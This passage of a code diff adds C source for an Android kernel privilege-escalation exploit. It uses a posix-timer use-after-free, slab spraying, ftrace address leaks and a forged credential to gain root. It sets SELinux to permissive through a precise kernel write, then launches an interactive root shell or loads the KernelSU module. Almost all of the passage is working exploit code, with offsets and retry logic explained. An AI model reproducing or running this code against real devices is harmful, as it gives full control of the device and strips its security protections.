+            logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
+                 tag, off, blob, page + blob);
+        }
+        else
+        {
+            build_payload(payload, off, 0, target);
+        }
+        slab_usage("pre-exec");
+        logf("[+] plant%d V=%#llx A=%#llx pfn=%#llx slab=%#llx slide=%#llx "
+             "recs=%d slab_own=%d/32 base=%#llx\n",
+             tag, V, V + 0x78, pfn, slab_pfn, g_slide, nrec, slab_own,
+             g_base);
+    }
+
+    atomic_store(&g_burst, 0);
+    atomic_store(&g_burst2, 0);
+    atomic_store(&g_stop_spray, 0);
+    {
+        int per = g_pool_n / SPRAY_THREADS;
+
+        for (int i = 0; i < SPRAY_THREADS; i++)
+        {
+            args[i].payload = payload;
+            args[i].sock_first = i * per;
+            args[i].sock_count = per;
+            args[i].cpu = i;
+            args[i].idx = i;
+            atomic_store(&g_spray_tids[i], -1);
+            pthread_create(&th[i], NULL, spray_thread, &args[i]);
+        }
+    }
+    /*
+     * Release the race without spray CPU contention; V is already captured,
+     * so the burst can start immediately after the zombie appears.
+     */
+    logf("[+] plant%d spray threads up\n", tag);
+    slab_base = slab_active();
+    logf("[+] plant%d slab_active=%ld\n", tag, slab_base);
+    if (g_timer_go_w >= 0)
+    {
+        if (write(g_timer_go_w, "x", 1) != 1)
+            logf("[-] timer go failed\n");
+        close(g_timer_go_w);
+        g_timer_go_w = -1;
+    }
+    logf("[+] plant%d go sent, waiting zombie\n", tag);
+
+    siginfo_t si;
+    if (wait_zombie(T, &si))
+    {
+        atomic_store(&g_stop_spray, 1);
+        atomic_store(&g_burst2, 1);
+        for (int i = 0; i < SPRAY_THREADS; i++)
+            pthread_join(th[i], NULL);
+        trace_stop();
+        logf("[-] plant%d no zombie; holding child\n", tag);
+        kill_target_group(T);
+        g_held++;
+        return;
+    }
+    logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
+         tag, T, etid, si.si_code, si.si_status);
+    if (si.si_code != CLD_KILLED)
+    {
+        atomic_store(&g_stop_spray, 1);
+        atomic_store(&g_burst2, 1);
+        for (int i = 0; i < SPRAY_THREADS; i++)
+            pthread_join(th[i], NULL);
+        trace_stop();
+        if (si.si_code == CLD_EXITED)
+        {
+            int st = 0;
+
+            /* execve succeeded: no stale node, safe to reap and retry. */
+            waitpid(T, &st, 0);
+            kill_target_group(T);
+            logf("[-] plant%d exec succeeded (status=%d); retryable\n",
+                 tag, si.si_status);
+            res->retry = 1;
+            free(payload);
+            return;
+        }
+        logf("[-] plant%d reap status not SIGKILL; holding zombie\n", tag);
+        kill_target_group(T);
+        g_held++;
+        return;
+    }
+    atomic_store(&g_burst, 1);
+    /*
+     * Phase 1 is already spraying.  When the victim page is freed, release
+     * phase 2 immediately; detecting the free before the allocation would
+     * otherwise leave the page to the next caller.
+     */
+    long t1 = now_ms();
+    int hit = 0;
+
+    while (!hit && now_ms() - t1 < 15000)
+    {
+        for (int cpu = 0; cpu < 8 && !hit; cpu++)
+        {
+            long m = read_fd(g_rawfd[cpu], raw, 32u << 20);
+
+            if (m <= 0)
+                continue;
+            if (scan_page_alloc_ours(raw, (size_t)m, slab_pfn))
+            {
+                hit = 1;
+            }
+            else if (!free_seen &&
+                     scan_page_free(raw, (size_t)m, slab_pfn))
+            {
+                free_seen = 1;
+                atomic_store(&g_burst2, 1);
+            }
+        }
+        /*
+         * Phase 2 has to start only once the victim's slab page is really
+         * back in the allocator, otherwise the spray races the free and the
+         * page is lost to somebody else.  Two ways to learn about it:
+         *
+         *  - a normal kernel emits mm_page_free for the discarded slab page;
+         *  - a PCP kernel keeps order-1 slab pages on the per-CPU lists and
+         *    emits nothing, so the only observable is /proc/slabinfo showing
+         *    the posix_timers_cache active count drop.
+         *
+         * Accept whichever arrives first, and keep a bounded fallback so a
+         * missing signal cannot wedge the plant forever.
+         */
+        if (!free_seen)
+        {
+            long act = slab_active();
+
+            if (slab_base > 0 && act > 0 && act < slab_base - 2000)
+            {
+                free_seen = 1;
+                logf("[+] plant%d pcp reclaim go (slab %ld -> %ld)\n",
+                     tag, slab_base, act);
+                atomic_store(&g_burst2, 1);
+            }
+            else if (now_ms() - t1 > 5000)
+            {
+                logf("[+] plant%d reclaim fallback after %ldms\n",
+                     tag, now_ms() - t1);
+                atomic_store(&g_burst2, 1);
+            }
+        }
+        if (!hit)
+            usleep(50);
+    }
+    atomic_store(&g_stop_spray, 1);
+    atomic_store(&g_burst2, 1);
+    for (int i = 0; i < SPRAY_THREADS; i++)
+        pthread_join(th[i], NULL);
+    trace_stop();
+    for (int cpu = 0; cpu < 8 && !hit; cpu++)
+    {
+        long m = read_fd(g_rawfd[cpu], raw, 32u << 20);
+
+        if (m > 0 && scan_page_alloc_ours(raw, (size_t)m, slab_pfn))
+            hit = 1;
+    }
+    logf("[+] plant%d free_seen=%d burst hit=%d after %ldms\n",
+         tag, free_seen, hit, now_ms() - t1);
+    if (!hit)
+    {
+        logf("[-] plant%d burst missed; holding zombie\n", tag);
+        kill_target_group(T);
+        g_held++;
+        return;
+    }
+
+    usleep(1000);
+    int st = 0;
+    waitpid(T, &st, 0);
+    kill_target_group(T);
+    logf("[+] plant%d reaped status=%#x\n", tag, st);
+    res->A = V + 0x78;
+    res->ok = 1;
+    logf("[+] plant%d write mode=%s target=%#llx\n", tag,
+         mode == 2 ? "fake" : "zero", target);
+    free(payload);
+}
+
+/*
+ * The child execs this binary so that it owns a private real cred.  The exec
+ * allocation is captured from the kmem trace; the child then blocks on fd 3
+ * and reports readiness on fd 4.  On success it returns the cred address and
+ * hands the pipe fds to the caller.
+ */
+static unsigned long long leak_cred(unsigned char *raw,
+                                    pid_t *out_pid, int *out_go, int *out_st,
+                                    int shell_mode,
+                                    unsigned long long *task_out)
+{
+    for (int attempt = 0; attempt < 4; attempt++)
+    {
+        int go[2], st[2];
+        pid_t p;
+        long n;
+        int c = 0, hello = 0, tc = 0;
+        unsigned long long R = 0, site = 0, task = 0;
+
+        if (pipe(go) || pipe(st))
+            return 0;
+        /*
+         * Start tracing before fork so copy_process()'s task_struct
+         * allocation is in the buffer.  The exec cred allocation follows.
+         */
+        trace_start();
+        p = fork();
+        if (p == 0)
+        {
+            int g2, s2;
+            char ch;
+
+            close(go[1]);
+            close(st[0]);
+            g2 = fcntl(go[0], F_DUPFD, 20);
+            s2 = fcntl(st[1], F_DUPFD, 20);
+            if (g2 < 0 || s2 < 0)
+                _exit(125);
+            close(go[0]);
+            close(st[1]);
+            dup2(g2, 3);
+            close(g2);
+            dup2(s2, 4);
+            close(s2);
+            pin(g_cpu);
+            if (read(3, &ch, 1) != 1)
+                _exit(126);
+            {
+                const char *cmode = g_full_shell ? "fullshell" :
+                                     (shell_mode ? "shell" :
+                                      (g_diag ? "diag" :
+                                       (g_fake_stage ? "fake" : "verify")));
+                char *const av[] = {(char *)"/proc/self/exe", (char *)"wait",
+                                    (char *)cmode, NULL};
+                char *const ep[] = {(char *)"PATH=/system/bin:/system/xbin", NULL};
+
+                execve("/proc/self/exe", av, ep);
+            }
+            _exit(127);
+        }
+        if (p < 0)
+        {
+            close(go[0]);
+            close(go[1]);
+            close(st[0]);
+            close(st[1]);
+            return 0;
+        }
+        close(go[0]);
+        close(st[1]);
+        if (write(go[1], "A", 1) != 1)
+            logf("[!] leak go write failed\n");
+        usleep(50000);
+        trace_stop();
+        n = read_cpu(g_cpu, raw, 48u << 20);
+        if (n > 0)
+        {
+            c = scan_cred_allocs(raw, (size_t)n, (int)p, &site, &R);
+            tc = scan_task_allocs(raw, (size_t)n, getpid(), &task);
+        }
+        if (R && (!g_fake_stage || task))
+        {
+            struct pollfd pf = {.fd = st[0], .events = POLLIN};
+
+            if (poll(&pf, 1, 2000) > 0 &&
+                read(st[0], &hello, sizeof(hello)) == sizeof(hello) &&
+                hello == CHILD_HELLO)
+            {
+                logf("[cred] attempt=%d child=%d R=%#llx site_low=%#llx "
+                     "recs=%d task=%#llx task_recs=%d\n",
+                     attempt, p, R, site & 0x1fffff, c, task, tc);
+                *out_pid = p;
+                *out_go = go[1];
+                *out_st = st[0];
+                *task_out = task;
+                return R;
+            }
+        }
+        logf("[cred] attempt=%d child=%d R=%#llx hello=%#x recs=%d "
+             "task=%#llx task_recs=%d failed\n",
+             attempt, p, R, hello, c, task, tc);
+        close(go[1]);
+        close(st[0]);
+        kill(p, SIGKILL);
+        waitpid(p, NULL, 0);
+    }
+    return 0;
+}
+
+static int wait_child_main(const char *mode)
+{
+    struct child_report rep;
+    char ch;
+    int hello = CHILD_HELLO;
+
+    pin(g_cpu);
+    if (write(4, &hello, sizeof(hello)) != sizeof(hello))
+        _exit(130);
+    if (read(3, &ch, 1) != 1)
+        _exit(131);
+    close(3);
+
+    memset(&rep, 0, sizeof(rep));
+    rep.magic = CHILD_MAGIC;
+    rep.uid = (int)syscall(SYS_getuid);
+    rep.euid = (int)syscall(SYS_geteuid);
+    logf("[child] woke uid=%d euid=%d\n", rep.uid, rep.euid);
+    if (rep.uid != 0)
+    {
+        rep.setuid_ret = -1;
+        /* The parent's gate reads setuid_ret/reuid, so fill in what was
+         * actually observed instead of leaving the memset zeros there: a
+         * report of "uid=0, euid=2000, setuid=0, reuid=0" would otherwise
+         * look like success. */
+        rep.reuid = (int)syscall(SYS_geteuid);
+        (void)write(4, &rep, sizeof(rep));
+        close(4);
+        logf("[-] child uid is not 0: cred write did not land\n");
+        _exit(3);
+    }
+
+    if (!strcmp(mode, "fake") || !strcmp(mode, "diag") ||
+        !strcmp(mode, "fullshell"))
+    {
+        char *const envp[] = {
+            (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
+            (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
+            (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
+            NULL};
+        int st = 0;
+        pid_t w;
+        int fl = 0;
+        int ef = 0;
+        logf("[childdiag] uid=%d euid=%d\n", rep.uid, rep.euid);
+        {
+            int sf = open("/sys/fs/selinux/enforce", O_WRONLY);
+
+            logf("[childdiag] open_enforce fd=%d errno=%d\n", sf, sf < 0 ? errno : 0);
+            if (sf >= 0)
+            {
+                ssize_t sn = write(sf, "0", 1);
+
+                logf("[childdiag] write_enforce=%zd errno=%d\n", sn, sn < 0 ? errno : 0);
+                if (sn == 1)
+                    fl |= 1;
+                close(sf);
+            }
+            else
+                ef = errno & 0x3f;
+        }
+        errno = 0;
+        {
+            ssize_t rw = write(4, &rep, sizeof(rep));
+            int re = errno;
+
+            logf("[childdiag] write_report=%zd errno=%d\n", rw, re);
+            if (rw == (ssize_t)sizeof(rep))
+                fl |= 2;
+        }
+        close(4);
+        logf("[fake] child uid=%d euid=%d; forking worker\n",
+             rep.uid, rep.euid);
+        w = fork();
+        if (w == 0)
+        {
+            if (!strcmp(mode, "fullshell"))
+            {
+                char *const av[] = {(char *)"sh", (char *)"-i", NULL};
+
+                logf("[fullshell] uid=%d euid=%d; exec sh -i with fake-cred caps\n",
+                     getuid(), geteuid());
+                errno = 0;
+                execve("/system/bin/sh", av, envp);
+                logf("[-] fullshell exec failed errno=%d\n", errno);
+                _exit(127);
+            }
+
+            char *const av[] = {(char *)"sh",
+                                (char *)"/data/local/tmp/ksu_stage.sh", NULL};
+
+            errno = 0;
+            execve("/system/bin/sh", av, envp);
+            {
+                int exec_errno = errno;
+                int script_access = access("/data/local/tmp/ksu_stage.sh", X_OK);
+                int script_errno = script_access < 0 ? errno : 0;
+
+                logf("[childdiag] worker_exec errno=%d script_access=%d script_errno=%d\n",
+                     exec_errno, script_access, script_errno);
+                errno = exec_errno;
+            }
+            _exit(127);
+        }
+        if (w > 0)
+            waitpid(w, &st, 0);
+        logf("[fake] worker exit=%#x flags=%d errno=%d\n", st, fl, ef);
+        _exit(0x40 | fl | ef | ((st & 0xff) << 8));
+    }
+
+    /*
+     * Plant 1 zeroes uid+gid only; egid is still 2000.  If it stays that way
+     * across execve(), cap_bprm's setgid downgrade intersects permitted with
+     * the old (empty) set and the expanded bset never becomes effective.
+     */
+    errno = 0;
+    {
+        long sg = syscall(SYS_setresgid, 0, 0, 0);
+
+        logf("[child] setresgid(0)=%ld errno=%d\n", sg, errno);
+    }
+    errno = 0;
+    rep.setuid_ret = (int)syscall(SYS_setuid, 0);
+    rep.setuid_errno = errno;
+    {
+        uid_t ru = 0, eu = 0, su = 0;
+
+        getresuid(&ru, &eu, &su);
+        rep.ruid = (int)ru;
+        rep.reuid = (int)eu;
+        rep.rsuid = (int)su;
+    }
+    (void)write(4, &rep, sizeof(rep));
+    close(4);
+    logf("[child] setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+         rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid);
+    if (rep.setuid_ret != 0)
+    {
+        logf("[-] setuid(0) failed; not running a shell\n");
+        _exit(4);
+    }
+
+    {
+        char *const envp[] = {
+            (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
+            (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
+            (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
+            NULL};
+
+        if (!strcmp(mode, "shell"))
+        {
+            char *const av[] = {(char *)"sh", (char *)"-i", NULL};
+
+            execve("/system/bin/sh", av, envp);
+        }
+        else
+        {
+            char *const av[] = {(char *)"sh", (char *)"-c",
+                                (char *)"id; cat /proc/self/attr/current 2>/dev/null; "
+                                        "echo ROOT_SHELL_OK",
+                                NULL};
+
+            execve("/system/bin/sh", av, envp);
+        }
+    }
+    logf("[-] shell exec failed errno=%d\n", errno);
+    _exit(5);
+}
+
+
+/* 安全探测：只 fork/创建定时器并读 trace，打印真实分配调用点，不触发 UAF */
+static void dump_sites(void)
+{
+    unsigned char *raw = malloc(48u << 20);
+    if (!raw) { logf("[-] alloc failed\n"); return; }
+    enable_events();
+    kick_rss();
+    usleep(50000);
+    if (discover_page_types(raw) != 0) { logf("[-] discover failed\n"); return; }
+    logf("[sites] page_alloc=%d page_free=%d\n", g_t_page_alloc, g_t_page_free);
+    prefill_timers(64);
+    trace_start();
+    pid_t p = fork();
+    if (p == 0) {
+        for (int i = 0; i < 64; i++) {
+            timer_t t;
+            timer_create(CLOCK_PROCESS_CPUTIME_ID, NULL, &t);
+        }
+        _exit(0);
+    }
+    waitpid(p, NULL, 0);
+    trace_stop();
+    long n = read_cpu(g_cpu, raw, 48u << 20);
+    logf("[sites] trace bytes=%ld\n", n);
+    int nt = 0, nk = 0;
+    if (n > 0) {
+        for (size_t i = 8; i + 32 <= (size_t)n; i += 4) {
+            unsigned long long site = u64(raw, i);
+            unsigned long long ptr = u64(raw, i + 8);
+            unsigned long long req = u64(raw, i + 16);
+            unsigned long long alc = u64(raw, i + 24);
+            if (!is_kernel_ptr(ptr) || !is_kernel_ptr(site))
+                continue;
+            if (req == TIMER_ALLOC && alc == TIMER_ALLOC && nt < 6) {
+                logf("[site] timer low=%#llx addr=%#llx\n", site & 0x1fffff, ptr);
+                nt++;
+            } else if (nk < 60 && req > 0) {
+                logf("[rec] low=%#llx req=%#llx alloc=%#llx ptr=%#llx\n",
+                     site & 0x1fffff, req, alc, ptr);
+                nk++;
+            }
+        }
+    }
+    free(raw);
+}
+
+int main(int argc, char **argv)
+{
+    unsigned char *raw;
+    int shell_mode = 0, leak_only = 0, ids_only = 0;
+
+    setvbuf(stdout, NULL, _IONBF, 0);
+    setsid();
+    signal(SIGHUP, SIG_IGN);
+    signal(SIGINT, SIG_IGN);
+    signal(SIGTERM, SIG_IGN);
+    signal(SIGPIPE, SIG_IGN);
+    if (argc > 1 && !strcmp(argv[1], "wait"))
+        return wait_child_main(argc > 2 ? argv[2] : "verify");
+
+    if (argc > 1 && !strcmp(argv[1], "shell"))
+    {
+        shell_mode = 1;
+        g_full_shell = 1;
+        g_fake_stage = 1;
+    }
+    if (argc > 1 && !strcmp(argv[1], "sites")) {
+        setvbuf(stdout, NULL, _IONBF, 0);
+        pin(g_cpu);
+        logf("[+] pid=%d cpu=%d\n", getpid(), g_cpu);
+        dump_sites();
+        return 0;
+    }
+    if (argc > 1 && !strcmp(argv[1], "leak"))
+        leak_only = 1;
+    if (argc > 1 && !strcmp(argv[1], "ids"))
+        ids_only = 1;
+    if (argc > 1 && !strcmp(argv[1], "diag"))
+    {
+        g_fake_stage = 1;
+        g_diag = 1;
+    }
+    if (argc > 1 && !strcmp(argv[1], "fake"))
+        g_fake_stage = 1;
+
+    raw = malloc(48u << 20);
+    if (!raw)
+        return 1;
+    if (argc > 2 && !strcmp(argv[1], "cpu"))
+        g_cpu = atoi(argv[2]);
+
+    if (argv[0] && argv[0][0] == '\0')
+        _exit(42);
+
+    {
+        struct rlimit rl;
+
+        if (!getrlimit(RLIMIT_NOFILE, &rl))
+        {
+            rl.rlim_cur = rl.rlim_max;
+            if (rl.rlim_cur > 65536)
+                rl.rlim_cur = 65536;
+            (void)setrlimit(RLIMIT_NOFILE, &rl);
+        }
+    }
+
+    pin(g_cpu);
+    logf("[+] pid=%d cpu=%d\n", getpid(), g_cpu);
+    {
+        unsigned long long cs = slab_object_size("cred_jar");
+        unsigned long long ts = slab_object_size("posix_timers_cache");
+        struct utsname un;
+
+        if (cs)
+        {
+            if (cs != CRED_ALLOC)
+                logf("[!] cred_jar object size is %#llx, profile says %#llx\n",
+                     cs, CRED_ALLOC);
+            g_cred_alloc = cs;
+        }
+        logf("[+] cred_jar obj=%#llx (profile %#llx) posix_timers obj=%#llx\n",
+             g_cred_alloc, CRED_ALLOC, ts);
+        if (ts && ts != TIMER_ALLOC)
+            logf("[!] posix_timers_cache object size %#llx, profile %#llx\n",
+                 ts, TIMER_ALLOC);
+        if (!uname(&un))
+        {
+            logf("[+] uname -r = %s\n", un.release);
+            if (strncmp(un.release, "6.1.172-android14-11", 19))
+                logf("[!] kernel release does not match this profile\n");
+        }
+    }
+    enable_events();
+    kick_rss();
+    usleep(50000);
+
+    {
+        int discovered = 0;
+
+        for (int attempt = 1; attempt <= 3; attempt++)
+        {
+            logf("[+] page event discovery attempt=%d/3\n", attempt);
+            if (discover_page_types(raw) == 0)
+            {
+                discovered = 1;
+                break;
+            }
+            usleep(500000);
+        }
+        if (!discovered)
+        {
+            logf("[-] page event discovery failed; no UAF was triggered\n");
+            return 1;
+        }
+    }
+    if (ids_only)
+        return 0;
+
+    g_base = calibrate_base(raw);
+    if (!g_base)
+    {
+        logf("[-] base calibration failed\n");
+        return 1;
+    }
+    prefill_timers(PREFILL_TIMERS);
+
+    pid_t C = -1;
+    int go_fd = -1, st_fd = -1;
+    unsigned long long R = leak_cred(raw, &C, &go_fd, &st_fd, shell_mode,
+                                     &g_child_task);
+    if (!R)
+    {
+        logf("[-] cred leak failed\n");
+        return 1;
+    }
+    logf("[+] child=%d cred=%#llx target=%#llx\n", C, R, R + 8);
+    if (leak_only)
+    {
+        close(go_fd);
+        close(st_fd);
+        kill(C, SIGKILL);
+        waitpid(C, NULL, 0);
+        logf("[+] leak-only run complete\n");
+        return 0;
+    }
+    if (g_fake_stage && !g_full_shell && write_ksu_script() != 0)
+    {
+        /* No usable stage script means no handoff.  Stop before the plants
+         * touch anything, and release the blocked child the same way the
+         * leak-only path does. */
+        close(go_fd);
+        close(st_fd);
+        kill(C, SIGKILL);
+        waitpid(C, NULL, 0);
+        logf("[-] stage script not usable; aborting before any plant\n");
+        return 1;
+    }
+    ensure_pool();
+    ensure_raw();
+
+    if (!g_fake_stage)
+    {
+        struct plant_res r;
+        memset(&r, 0, sizeof(r));
+        for (int a = 0; a < 3 && !r.ok; a++)
+        {
+            logf("[+] plant attempt %d/3\n", a + 1);
+            run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
+        }
+        if (!r.ok)
+            park_forever("no successful plant");
+        if (g_child_task)
+        {
+            if (defeat_vr(g_child_task, raw))
+                park_forever("shell vr de-tag failed");
+        }
+        else
+            logf("[-] shell vr de-tag skipped: child task not leaked\n");
+    }
+    else
+    {
+        struct plant_res fc;
+
+        if (!g_child_task)
+            park_forever("child task not leaked");
+
+        /* SELinux must be Permissive before the child runs anything, and this
+         * write is load-bearing -- skipping it was tried and does not work.
+         *
+         * The child carries the fabricated cred: uid 0, CAP_FULL_SET, and a
+         * blob page we filled ourselves.  With SELinux Enforcing it still gets
+         * EACCES on /sys/fs/selinux/enforce and its report never reaches the
+         * parent (`child report missing (n=0)`), because the forged blob does
+         * not land in selinux's slot of the stacked LSM blob.  Permissive is
+         * what makes the child able to act at all.
+         *
+         * The plant also has to come first for a second reason: `g_slide` is
+         * derived from the timer allocation site captured during a plant, and
+         * defeat_vr() cannot compute the absolute address of
+         * __tracepoint_sys_exit without it.
+         *
+         * THE OFFSET IS state-7, NOT state.  This is measured, not inherited
+         * on faith.  rb_erase stores a pointer, so the primitive is an 8-byte
+         * zero.  BTF gives the struct head as
+         *
+         *   +0x0 enforcing(_Bool)  +0x1 initialized(_Bool)  +0x2 policycap[8]
+         *
+         * Writing at +0 clears `enforcing` AND `initialized`, and
+         * selinux_initialized() == false poisons everything: every
+         * security_sid_to_context_core() fails ("called before initial
+         * load_policy on unknown SID"), zygote aborts each app it forks with
+         *
+         *   JNI FatalError: selinux_android_setcontext(...) failed
+         *
+         * and system_server ends up with an empty registry -- `service list`
+         * returns "Found 0 services", which from the outside reads as "the
+         * KernelSU manager opens and closes itself".
+         *
+         * state-7 makes the same 8-byte window end exactly at `enforcing`, so
+         * `initialized` and `policycap` survive.  The seven bytes at
+         * [state-7, state) belong to whatever precedes the struct in .bss;
+         * they are clobbered, and the measured cost is nothing observable --
+         * the framework came up normally with zero aborts. */
+        logf("[+] fake: set SELinux permissive before vr\n");
+        g_rel_mode = 1;
+        g_rel_static = SELINUX_STATE_STATIC - 7;
+        g_rel_off = 0;
+        /* This plant is a pure race and misses often -- several consecutive
+         * cold-boot attempts have been seen to miss it outright.  Every miss is
+         * retryable (the target just exec'd before the stale node was
+         * reclaimed), so a few more attempts are free.  If even those miss,
+         * exit instead of parking: the caller starts a fresh process, which is
+         * much faster than a human having to kill a stuck attempt. */
+        if (stage_write_retry(0, 0, "selinux", raw, 8, NULL))
+        {
+            logf("[!] selinux write missed 8 times; exiting for a fresh attempt\n");
+            return 1;
+        }
+        g_rel_mode = 0;
+        logf("[+] SELinux permissive set; getenforce=%s\n", getenforce_now());
+        logf("[+] waiting 10s before vr de-tag\n");
+        sleep(10);
+
+        if (defeat_vr(g_child_task, raw))
+            park_forever("vr de-tag failed");
+        memset(&fc, 0, sizeof(fc));
+/*
+ * The self-parent erase takes the RB_EMPTY_NODE WARN; this profile's
+ * panic_on_warn is 0.  The sysctl is only readable after SELinux is
+ * off, so the WARN cannot be gated before this plant.
+ *
+ * Point task->cred at the reclaimed page.  The fake cred starts at
+ * the stale node address; rb_erase dirties uid/gid with the target,
+ * so one zero write repairs them.
+ */
+{
+    int plant_rc = stage_write_retry(g_child_task + OFF_TASK_CRED, 2,
+                                     "fake_cred", raw, 3, &fc);
+
+    if (plant_rc < 0)
+        park_forever("fake cred write failed");
+    if (plant_rc > 0)
+    {
+        // Every miss took the exec-success path: no stale timer node
+        // is held, so the blocked cred child can be cleaned up.
+        logf("[!] fake cred retry exhausted without a plant; cleaning up\n");
+        close(go_fd);
+        close(st_fd);
+        kill(C, SIGKILL);
+        waitpid(C, NULL, 0);
+        for (int i = 0; i < g_pool_n; i++)
+        {
+            close(g_pool[i][0]);
+            close(g_pool[i][1]);
+        }
+        return 1;
+    }
+}
+        if (!g_slide)
+            park_forever("no KASLR slide");
+        logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
+             SELINUX_STATE_STATIC + g_slide);
+        if (stage_write_retry(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, 3, NULL))
+            park_forever("fake uid fix failed");
+        /* euid shares the word with the rb_left target on this layout, so it
+         * needs its own zero plant (see the cred word grid in run_plant). */
+        if (stage_write_retry(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, 3, NULL))
+            park_forever("fake euid fix failed");
+
+    }
+    logf("[+] cred writes landed, waking child\n");
+
+    if (write(go_fd, "A", 1) != 1)
+        logf("[!] child wake write failed\n");
+    close(go_fd);
+
+    {
+        struct child_report rep;
+        struct pollfd pf = {.fd = st_fd, .events = POLLIN};
+        ssize_t rn = -1;
+
+        if (poll(&pf, 1, 10000) > 0)
+            rn = read(st_fd, &rep, sizeof(rep));
+        close(st_fd);
+        if (rn == (ssize_t)sizeof(rep) && rep.magic == CHILD_MAGIC)
+        {
+            logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+                 rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno,
+                 rep.ruid, rep.reuid, rep.rsuid);
+            if (rep.uid == 0 && rep.euid == 0 && rep.setuid_ret == 0 &&
+                rep.reuid == 0)
+                g_root_ok = 1;
+            else
+                logf("[!] child did not reach root "
+                     "(uid=%d euid=%d setuid=%d resuid=%d/%d/%d)\n",
+                     rep.uid, rep.euid, rep.setuid_ret,
+                     rep.ruid, rep.reuid, rep.rsuid);
+        }
+        else
+        {
+            logf("[!] child report missing (n=%zd)\n", rn);
+        }
+    }
+
+    {
+        int st = 0;
+
+        if (waitpid(C, &st, 0) == C)
+            logf("[+] child exit status=%#x\n", st);
+    }
+    if (g_held == 0)
+        logf("[+] success condition met: all exploit plants were reclaimed\n");
+    else
+        logf("[!] failure condition: %d exploit plant(s) were not reclaimed; reboot required\n",
+             g_held);
+    /* diag shares the fake chain but its stage script only prints
+     * diagnostics -- it loads no module.  Letting it fall into the handoff
+     * would have the parent wait for a `kernelsu` this run never asked for.
+     * It still falls through to the g_held check below. */
+    if (g_fake_stage && !g_full_shell && !g_diag)
+    {
+        /* Hard gate: never touch the KernelSU manager unless the credential
+         * switch actually landed.
+         *
+         * Observed failure mode: the child's first report read
+         * `uid=2000 euid=2000 resuid=0/0/0` -- the cred pointers had been
+         * rewritten but the uid field repair had not taken, so it was not
+         * root.  The old code logged a warning and carried on: it ran the
+         * stage script (which reported `ksu missing` and did nothing) and then
+         * restarted the manager against a driver that was never loaded, which
+         * from the outside reads as "KSU opens, says not installed, and closes
+         * by itself".
+         *
+         * Nothing below is safe on a half-successful run: the stage script is
+         * only meaningful after a real root child.  Bail out and let the caller
+         * start a fresh attempt. */
+        if (!g_root_ok)
+        {
+            logf("[!] root child did not reach uid 0; skipping KernelSU "
+                 "handoff and manager patching entirely\n");
+            return 1;
+        }
+        logf("[+] root confirmed (uid 0); starting KernelSU handoff\n");
+        /* The stage script (driven by the root child) loads kernelsu.ko and
+         * runs post-fs-data / services / boot-completed.  Wait for the module
+         * to appear before touching the manager -- starting it against a
+         * driver-less KSU is what produced "not installed". */
+        {
+            int mod_ok = 0;
+
+            for (int i = 0; i < 120; i++)
+            {
+                FILE *f = fopen("/proc/modules", "r");
+                char line[256];
+
+                if (f)
+                {
+                    while (fgets(line, sizeof(line), f))
+                        if (!strncmp(line, "kernelsu ", 9))
+                        {
+                            mod_ok = 1;
+                            break;
+                        }
+                    fclose(f);
+                }
+                if (mod_ok)
+                    break;
+                usleep(500000);
+            }
+            if (!mod_ok)
+            {
+                logf("[!] kernelsu module never appeared; not starting the "
+                     "manager\n");
+                return 1;
+            }
+            logf("[+] kernelsu module resident; proceeding to manager\n");
+        }
+
+        /* The module being resident is not the same as the handoff being
+         * complete: post-fs-data / services / boot-completed can still fail
+         * (a mislabelled ksud, a permission problem under restored Enforcing)
+         * and the manager would then start against an unconfigured driver.
+         * The stage script publishes its own verdict on stdout; require it. */
+        {
+            int init_ok = 0;
+            FILE *f = fopen("/data/local/tmp/ksud-init.log", "r");
+            char line[512];
+
+            if (f)
+            {
+                while (fgets(line, sizeof(line), f))
+                    if (!strncmp(line, "__INIT_DONE__", 13))
+                    {
+                        init_ok = 1;
+                        break;
+                    }
+                fclose(f);
+            }
+            if (!init_ok)
+            {
+                logf("[!] ksud init stages did not complete; not starting the "
+                     "manager\n");
+                return 1;
+            }
+            logf("[+] ksud init stages complete; starting manager\n");
+        }
+
+        /* No seccomp patching.  No manager patching of any kind.
+         *
+         * An earlier revision zeroed `thread_info.flags` and then
+         * `seccomp.mode` on candidate tasks captured from zygote's forks, on
+         * the theory that the manager needs TIF_SECCOMP clear before it can
+         * talk to the driver.  That theory does not hold, and acting on it is
+         * destructive:
+         *
+         *  - Unnecessary.  A manager process whose own /proc/<pid>/status
+         *    still read `Seccomp: 2` connected fine (logcat showed
+         *    `KsuService: getPackages: 674` and the UI rendered jailbreak
+         *    mode).  The driver fd does not care.
+         *  - Unprovable target.  ftrace kmem records carry the *parent* pid;
+         *    there is no way to tell which fork is the manager, so the capture
+         *    accepted several candidates and patched all of them.
+         *  - Destructive.  Zeroing the whole flags word also clears TIF_32BIT
+         *    and every other bit on a live task; that has been observed to
+         *    panic the kernel during the capture itself.
+         *
+         * What the driver really needs is a manager started *after* the LKM is
+         * live and configured: libksud opens the driver once and keeps the fd,
+         * so an instance started earlier caches a dead handle and never
+         * retries.  Everything the handoff needs is already done by this
+         * point -- the root child drove ksud late-load, kernelsu.ko is
+         * resident, the init stages ran -- so one clean start is all that is
+         * left. */
+        logf("[+] starting KSU manager after verified handoff\n");
+        {
+            int stop_rc = system("am force-stop " KSU_PKG " 2>/dev/null");
+
+            usleep(500000);
+            if (stop_rc != 0)
+            {
+                /* A manager that survived the stop keeps the dead driver fd
+                 * it cached, so starting the activity again would just bring
+                 * that instance forward and produce the "opens then closes"
+                 * symptom. */
+                logf("[!] am force-stop failed (rc=%d); not starting the "
+                     "manager\n", stop_rc);
+                return 1;
+            }
+            if (system("am start -n " KSU_PKG "/.ui.MainActivity "
+                       ">/dev/null 2>&1") != 0)
+            {
